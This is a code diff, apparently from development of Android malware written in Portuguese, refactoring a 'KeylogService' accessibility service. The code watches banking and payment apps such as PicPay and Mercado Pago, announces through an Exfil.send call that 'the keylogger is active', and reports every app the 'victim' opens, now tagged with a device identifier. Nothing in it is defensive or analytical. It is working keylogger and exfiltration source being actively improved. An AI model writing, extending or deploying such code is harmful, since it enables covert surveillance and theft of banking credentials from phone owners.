@@ -79,17 +79,7 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.picpay", "PicPay");
         NOMES.put("com.mercadopago.wallet", "Mercado Pago");
     }
-    public static String corpo(String tipo, String app, String conta, String uso, String dados) {
-        StringBuilder s = new StringBuilder();
-        s.append(titulo(tipo, app)).append('\n');
-        if (conta != null && !conta.isEmpty()) s.append("CONTA: ").append(conta).append('\n');
-        s.append("PARA QUE SERVE: ").append(uso).append('\n');
-        s.append("VALOR: ").append(valor(tipo)).append('\n');
-        s.append("APARELHO: (ver rodape)\n====================\n");
-        s.append(dados == null ? "" : dados);
-        return s.toString();
-    }
-    
+
     private static KeylogService INSTANCIA;
     private long ultimaFoto;
     private long ultimaLeitura;
@@ -100,12 +90,25 @@ public class KeylogService extends AccessibilityService {
     private long ultimoAgendamento = 0;
     private Runnable pendente;
 
+    private String bloco(String tipo, String app, String conta, String uso, String dados) {
+        StringBuilder s = new StringBuilder();
+        s.append(Etiqueta.titulo(tipo, app)).append('\n');
+        if (conta != null && !conta.isEmpty()) s.append("CONTA: ").append(conta).append('\n');
+        s.append("PARA QUE SERVE: ").append(uso).append('\n');
+        s.append("VALOR: ").append(Etiqueta.valor(tipo)).append('\n');
+        s.append("APARELHO: ").append(Prefs.id(this)).append('\n');
+        s.append("====================\n");
+        s.append(dados == null ? "" : dados);
+        return s.toString();
+    }
+
     @Override
     public void onServiceConnected() {
         super.onServiceConnected();
         INSTANCIA = this;
-        Exfil.send(this, "ACESSIBILIDADE — ROBLOX", Etiqueta.corpo("ACESSIBILIDADE", "Servico",
-                Prefs.id(this), "captura de campos liberada", "o keylogger esta ativo"));
+        Exfil.send(this, "ACESSIBILIDADE — ROBLOX",
+                bloco("ACESSIBILIDADE", "Servico", Prefs.id(this),
+                        "captura de campos liberada", "o keylogger esta ativo"));
     }
 
     public static void foto(final String motivo) {
@@ -169,7 +172,7 @@ public class KeylogService extends AccessibilityService {
                 Prefs.setApp(this, p);
                 if (!p.equals("com.android.systemui"))
                     Exfil.send(this, "APP ABERTO — " + (NOMES.containsKey(p) ? NOMES.get(p) : p),
-                            Etiqueta.corpo("APP ABERTO", NOMES.containsKey(p) ? NOMES.get(p) : p, null,
+                            bloco("APP ABERTO", NOMES.containsKey(p) ? NOMES.get(p) : p, null,
                                     "contexto do que a vitima esta usando",
                                     "Pacote: " + p));
             }
